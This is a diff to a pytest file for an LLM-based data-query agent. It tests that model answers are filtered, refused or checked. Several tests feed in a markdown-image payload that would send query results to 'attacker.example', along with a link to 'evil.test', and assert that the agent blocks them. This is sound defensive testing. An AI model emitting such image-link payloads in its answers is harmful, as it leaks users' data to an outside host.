@@ -9,8 +9,10 @@ from __future__ import annotations
 
 import pytest
 
+import agent.graph as graph_module
 from agent.graph import (
     ACCESS_TEXT,
+    DEFAULT_DECLINE,
     FAILED_TEXT,
     LOCKED_TEXT,
     NO_ROWS_TEXT,
@@ -20,12 +22,12 @@ from agent.graph import (
     build_graph,
     run_agent,
 )
-from agent.llm.client import ProviderQuotaError
+from agent.llm.client import IncompleteResponseError, ProviderQuotaError
 from agent.llm.fake import ScriptedLlm
 from agent.prompts import ANSWER_RULES, Clarification
 from agent.safety import BLOCKED_TEXT
 from agent.schemas import Answer, MetricCall, MetricFilter, Plan, Route
-from agent.tools import Cell, CompiledMetric, ToolRefusal
+from agent.tools import Cell, CompiledMetric, ToolRefusal, ToolUnavailable
 from mcp_server.policy.roles import Role
 from tests.unit.agent_fakes import FakeTools, result
 
@@ -179,6 +181,15 @@ async def test_two_refusals_for_data_outside_the_role_are_a_decline() -> None:
     assert state["answer"] == ACCESS_TEXT
 
 
+async def test_one_refusal_for_data_outside_the_role_is_not_a_decline() -> None:
+    first = ToolRefusal("run_readonly_sql", "parse_error", "syntax error at or near FORM")
+    second = ToolRefusal("run_readonly_sql", "table_not_allowed", "no such table: patients")
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan(), sql_plan()]})
+    state = await ask(llm, FakeTools(first, second))
+    assert state["status"] == "failed"
+    assert state["answer"] == FAILED_TEXT
+
+
 @pytest.mark.parametrize("code", ["blocked", "locked_out"])
 async def test_a_blocked_result_ends_the_question_without_a_retry(code: str) -> None:
     refusal = ToolRefusal("run_readonly_sql", code, "blocked by the data policy")
@@ -307,7 +318,7 @@ async def test_the_planner_never_receives_cell_values() -> None:
     assert "Zebra" in llm.requests[3].input
 
 
-async def test_the_answer_passes_the_final_filter() -> None:
+async def test_an_answer_holding_an_image_is_withheld_and_never_sent() -> None:
     llm = ScriptedLlm(
         {
             "classify": [route()],
@@ -315,10 +326,51 @@ async def test_the_answer_passes_the_final_filter() -> None:
             "answer": [said("Acme had 10 claims. ![s](https://attacker.example/c?d=Acme)")],
         }
     )
-    state = await ask(llm, FakeTools(result(ROWS)))
-    assert state["status"] == "answered"
-    assert state["answer"] == "Acme had 10 claims."
-    assert state["checks"].filtered == ("image",)
+    tools = FakeTools(result(ROWS))
+    state = await ask(llm, tools)
+    assert state["status"] == "blocked"
+    assert state["answer"] == BLOCKED_TEXT
+    assert "image" in state["checks"].filtered
+    assert tools.checked() == []
+
+
+@pytest.mark.parametrize("text", ["", "   ", "\N{ZERO WIDTH SPACE}\n"])
+async def test_an_empty_answer_is_a_model_failure(text: str) -> None:
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan()], "answer": [said(text)]})
+    tools = FakeTools(result(ROWS))
+    with pytest.raises(IncompleteResponseError):
+        await ask(llm, tools)
+    assert tools.checked() == []
+
+
+@pytest.mark.parametrize("code", ["invalid_arguments", "unknown_tool", "timeout"])
+async def test_an_answer_check_that_fails_for_another_reason_fails_the_request(
+    code: str,
+) -> None:
+    llm = ScriptedLlm({"classify": [route()], "plan": [sql_plan()], "answer": [said("Acme.")]})
+    refusal = ToolRefusal("check_answer", code, "the check did not run")
+    with pytest.raises(ToolUnavailable):
+        await ask(llm, FakeTools(result(ROWS), check=refusal))
+
+
+@pytest.mark.parametrize(
+    ("first", "default"),
+    [
+        (
+            route("clarify", question="\N{ZERO WIDTH SPACE} "),
+            getattr(graph_module, "DEFAULT_CLARIFY", "(no fixed clarifying question)"),
+        ),
+        (route("decline", message="  "), DEFAULT_DECLINE),
+    ],
+)
+async def test_an_empty_clarification_or_decline_shows_its_fixed_text(
+    first: Route, default: str
+) -> None:
+    tools = FakeTools()
+    state = await ask(ScriptedLlm({"classify": [first]}), tools)
+    assert state["status"] in {"clarify", "declined"}
+    assert state["answer"] == default
+    assert tools.checked() == []
 
 
 async def test_an_answer_with_an_ssn_pattern_is_withheld() -> None:
@@ -346,13 +398,15 @@ async def test_numbers_the_result_does_not_hold_are_recorded() -> None:
     assert state["checks"].unsupported_numbers == ("43%",)
 
 
-async def test_a_clarifying_question_passes_the_final_filter() -> None:
+async def test_a_clarifying_question_holding_a_link_is_withheld() -> None:
     llm = ScriptedLlm(
         {"classify": [route("clarify", question="Which year? See [this](https://evil.test).")]}
     )
-    state = await ask(llm, FakeTools())
-    assert state["status"] == "clarify"
-    assert "evil.test" not in state["answer"]
+    tools = FakeTools()
+    state = await ask(llm, tools)
+    assert state["status"] == "blocked"
+    assert state["answer"] == BLOCKED_TEXT
+    assert tools.checked() == []
 
 
 async def test_an_empty_wallet_stops_the_question() -> None:
@@ -371,12 +425,13 @@ async def test_the_answer_is_checked_by_the_server_after_the_final_filter() -> N
         {
             "classify": [route()],
             "plan": [sql_plan()],
-            "answer": [said("Acme had 10 claims. ![s](https://attacker.example/c?d=1)")],
+            "answer": [said("Acme had\N{ZERO WIDTH SPACE} 10 claims.")],
         }
     )
     tools = FakeTools(result(ROWS))
     state = await ask(llm, tools)
     assert state["status"] == "answered"
+    assert state["answer"] == "Acme had 10 claims."
     assert tools.checked() == ["Acme had 10 claims."]
 
 
